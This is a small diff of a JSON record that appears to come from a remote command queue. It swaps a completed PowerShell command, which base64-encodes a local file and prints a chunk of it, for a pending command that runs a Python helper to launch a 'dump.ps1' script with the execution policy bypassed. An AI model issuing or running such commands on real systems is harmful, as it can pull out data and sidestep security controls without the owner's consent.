@@ -1,7 +1,6 @@
 {
-  "id": "23bccd54cf25",
-  "cmd": "$b64=[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\\AX-Runtime\\axuia.txt')); $b64.Substring(0,10148)",
-  "state": "done",
-  "created": "2026-12-09T13:28:47Z",
-  "doneAt": "2026-12-09T13:28:56Z"
+  "id": "291df1f6bd35",
+  "cmd": "python C:\\Temp\\pc1.py sh 'powershell -NoProfile -ExecutionPolicy Bypass -File C:\\Temp\\dump.ps1'",
+  "state": "pending",
+  "created": "2026-12-09T13:29:17Z"
 }
